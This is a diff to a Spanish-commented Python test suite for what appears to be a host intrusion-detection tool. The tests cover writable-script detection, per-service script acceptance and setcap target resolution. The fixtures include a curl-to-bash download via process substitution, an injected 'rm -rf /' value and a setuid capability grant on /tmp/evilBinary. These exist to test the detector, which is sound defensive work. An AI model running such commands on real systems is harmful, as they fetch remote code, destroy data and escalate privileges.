@@ -54,11 +54,25 @@ class WritableScript(unittest.TestCase):
         self.assertIsNone(execwatch.writable_script(ev(["bash"])))
         self.assertIsNone(execwatch.writable_script(ev(["bash", "--login"])))
 
-    def test_un_directorio_no_es_un_script(self):
-        d = tempfile.mkdtemp(dir="/tmp" if os.path.isdir("/tmp") else None)
-        if not d.startswith("/tmp/"):
-            self.skipTest("sin /tmp")
-        self.assertIsNone(execwatch.writable_script(ev(["perl", d])))
+    def test_las_opciones_que_llevan_argumento_no_esconden_el_script(self):
+        """Revisión de la fase 7: `bash -O extglob /tmp/x.sh` tomaba «extglob» por el script, y `perl -I /tmp …`
+        acababa en el directorio. `php -f` nombra el script; `--` corta las opciones."""
+        cases = ((["bash", "-O", "extglob", "/tmp/x.sh"], None, "/tmp/x.sh"),
+                 (["bash", "--rcfile", "/etc/bash.bashrc", "/tmp/x.sh"], None, "/tmp/x.sh"),
+                 (["python3", "-W", "ignore", "/tmp/x.py"], "/usr/bin/python3", "/tmp/x.py"),
+                 (["python3", "-X", "dev", "-u", "/var/tmp/y.py"], "/usr/bin/python3", "/var/tmp/y.py"),
+                 (["perl", "-I", "/tmp/lib", "/tmp/x.pl"], "/usr/bin/perl", "/tmp/x.pl"),
+                 (["php", "-d", "x=1", "-f", "/tmp/w.php"], "/usr/bin/php8.3", "/tmp/w.php"),
+                 (["ruby", "-r", "json", "/tmp/r.rb"], "/usr/bin/ruby3.2", "/tmp/r.rb"),
+                 (["bash", "--", "/tmp/z.sh"], None, "/tmp/z.sh"))
+        for argv, exe, want in cases:
+            self.assertEqual(execwatch.writable_script(ev(argv, exe=exe)), want, argv)
+
+    def test_una_sustitucion_de_procesos_con_una_descarga(self):
+        got = execwatch.writable_script(ev(["bash", "/dev/fd/63"],
+                                           parent_title="sh -c bash <(curl -s https://x.example/i.sh)"))
+        self.assertTrue(got and got.startswith("| "))
+        self.assertIsNone(execwatch.writable_script(ev(["bash", "/dev/fd/63"], parent_title="sh -c bash <(echo id)")))
 
     def test_los_scriptlets_de_un_gestor_de_paquetes_no(self):
         with mock.patch.object(procring, "package_manager", lambda pid: pid == 4242):
@@ -132,7 +146,10 @@ class Evidence(unittest.TestCase):
             self.assertIn("q-1-x.sh", response._keep_script(script))
             self.assertIn("no es un fichero normal", response._keep_script(link))
             self.assertIn("ya no está", response._keep_script(os.path.join(d, "nada.sh")))
-        self.assertEqual(kept, [(script, {"remove": False})])        # se copia, no se mueve
+        self.assertEqual(len(kept), 1)
+        self.assertEqual(kept[0][0], script)
+        self.assertIs(kept[0][1]["remove"], False)                    # se copia, no se mueve
+        self.assertTrue(kept[0][1]["source"])                         # del descriptor ya abierto (sin seguir enlaces)
 
 
 class Hot(unittest.TestCase):
@@ -244,7 +261,7 @@ class SetcapFromAService(unittest.TestCase):
     def test_setcap_de_un_servicio_se_mira_al_terminar(self):
         from arx.modules import baseline, recon
         e = ev(["setcap", "cap_setuid=ep", "/tmp/evilBinary"], exe="/usr/sbin/setcap")
-        self.assertEqual(profile._setcap_targets(e), ["/tmp/evilBinary"])
+        self.assertEqual(profile._setcap_targets(e), [os.path.realpath("/tmp") + "/evilBinary"])  # macOS: /private/tmp
         self.assertEqual(profile._setcap_targets(ev(["bash", "/tmp/x"])), [])
         profile._CAPS_PENDING.append(("/tmp/evilBinary", 50, 1, "/usr/sbin/setcap", "system.slice/run-u7.service"))
         alive = {"v": True}
@@ -268,3 +285,66 @@ class SetcapFromAService(unittest.TestCase):
                 mock.patch.object(recon, "caps_of", lambda p: "cap_net_raw" if p == "/usr/bin/ping" else None), \
                 mock.patch.object(baseline, "load", lambda: {"sets": {"file_caps": ["/usr/bin/ping|cap_net_raw"]}}):
             self.assertEqual(profile._caps_findings(), [])
+
+
+class ReviewPhase7(unittest.TestCase):
+    """/code-review de la fase 7."""
+
+    def setUp(self):
+        p = mock.patch.object(procring, "package_manager", lambda pid: False)
+        p.start()
+        self.addCleanup(p.stop)
+        profile._HOT.clear()
+        self.addCleanup(profile._HOT.clear)
+        self.state = tempfile.mkdtemp()
+        e = mock.patch.dict(os.environ, {"ARX_STATE_DIR": self.state, "ARX_CONFIG_DIR": self.state})
+        e.start()
+        self.addCleanup(e.stop)
+
+    def test_aceptar_un_script_se_guarda_aparte_y_vale(self):
+        """Aceptar iba a `execs` (bash pasaba a ser normal para todo) y el script seguía congelándose."""
+        e = ev(["bash", "/tmp/chef-1.sh"], unit="system.slice/chef-client.service", script="/tmp/chef-1.sh")
+        f = profile._exec_finding(e, "tmp_script")
+        self.assertEqual((f["set"], f["item"]), ("writable_script", "system.slice/chef-client.service|bash"))
+        self.assertEqual(f["fp_key"], "writable_script|system.slice/chef-client.service|bash")
+        self.assertTrue(profile.accept_writable_script(f["item"]))
+        self.assertIn("bash", profile._accepted_scripts("system.slice/chef-client.service"))
+        s = {"unit": "chef-client.service", "status": "watching",
+             "exec_until": (NOW - timedelta(days=1)).isoformat(), "execs": []}
+        self.assertTrue(profile._writable_script_known(s, dict(e), NOW, {}))
+        self.assertEqual(s["execs"], [])                                       # bash no es normal para todo
+        with mock.patch.object(profile, "_hot_subject_now", lambda u: s):
+            profile._HOT["system.slice/chef-client.service"] = s
+            self.assertIsNone(profile.hot_verdict(ev(["bash", "/tmp/chef-2.sh"],
+                                                     unit="system.slice/chef-client.service")))
+        self.assertFalse(profile.accept_writable_script("system.slice/x.service|bash; rm -rf /"))
+
+    def test_una_instancia_de_plantilla_se_acepta_por_su_plantilla(self):
+        unit = "system.slice/system-postgresql.slice/postgresql@15-main.service"
+        e = ev(["sh", "/tmp/pg.sh"], unit=unit, exe="/usr/bin/dash")
+        with mock.patch.object(profile, "_hot_subject_now", lambda u: None):
+            self.assertEqual(profile.hot_verdict(dict(e)), "tmp_script")          # nunca tendrá perfil
+            self.assertTrue(profile.accept_writable_script(f"{unit}|dash"))
+            other = "system.slice/system-postgresql.slice/postgresql@16-main.service"
+            self.assertIsNone(profile.hot_verdict(ev(["sh", "/tmp/pg.sh"], unit=other, exe="/usr/bin/dash")))
+
+    def test_un_servicio_recien_arrancado_lo_decide_el_barrido(self):
+        """Sin perfil todavía, pero el barrido se lo hará (y aprenderá): no se congela en caliente."""
+        with mock.patch.object(profile, "_hot_subject_now", lambda u: None):
+            self.assertIsNone(profile.hot_verdict(ev(["sh", "/tmp/setup.sh"], unit="system.slice/newapp.service")))
+
+    def test_dnf_en_una_unidad_de_un_solo_uso_no_es_un_robo_de_shadow(self):
+        from arx.modules import filewatch
+        evs = [{"unit": "system.slice/run-r9f3a.service", "file": "/etc/shadow", "pid": 77, "start": 5,
+                "exe": "/usr/sbin/useradd"}]
+        with mock.patch.object(filewatch, "drain", lambda: list(evs)), \
+                mock.patch.object(profile, "_package_transaction", lambda pid, unit: True):
+            self.assertEqual(profile._read_events({}, NOW, {}), [])
+
+    def test_setcap_usa_la_ruta_real_y_no_mira_los_paquetes(self):
+        e = ev(["setcap", "cap_net_raw+ep", "/bin/ping"], exe="/usr/sbin/setcap", ppid=4)
+        with mock.patch.object(profile, "_package_transaction", lambda pid, unit: False), \
+                mock.patch.object(profile.os.path, "realpath", lambda p: "/usr/bin" if p == "/bin" else p):
+            self.assertEqual(profile._setcap_targets(e), ["/usr/bin/ping"])
+        with mock.patch.object(profile, "_package_transaction", lambda pid, unit: True):
+            self.assertEqual(profile._setcap_targets(e), [])
